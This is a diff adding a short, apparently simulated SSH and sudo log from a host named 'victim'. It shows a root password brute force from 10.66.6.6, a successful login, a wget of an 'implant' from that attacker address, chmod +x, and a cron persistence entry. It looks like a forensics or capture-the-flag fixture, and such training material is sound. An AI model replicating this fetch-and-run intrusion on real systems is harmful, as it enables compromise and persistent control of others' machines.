@@ -1,0 +1,9 @@
+Mar 10 02:13:58 victim sshd[2209]: Failed password for root from 10.66.6.6 port 44110 ssh2
+Mar 10 02:14:01 victim sshd[2211]: Failed password for root from 10.66.6.6 port 44122 ssh2
+Mar 10 02:14:07 victim sshd[2213]: Failed password for root from 10.66.6.6 port 44130 ssh2
+Mar 10 02:14:12 victim sshd[2215]: Accepted password for root from 10.66.6.6 port 44141 ssh2
+Mar 10 02:14:12 victim sshd[2215]: pam_unix(sshd:session): session opened for user root by (uid=0)
+Mar 10 02:15:44 victim sudo:    root : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/wget http://10.66.6.6/implant
+Mar 10 02:15:51 victim sudo:    root : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/bin/chmod +x /root/.implant
+Mar 10 02:16:03 victim cron[2240]: (root) CMD (/root/.implant NCD2026_persist)
+Mar 10 02:16:20 victim sshd[2215]: pam_unix(sshd:session): session closed for user root
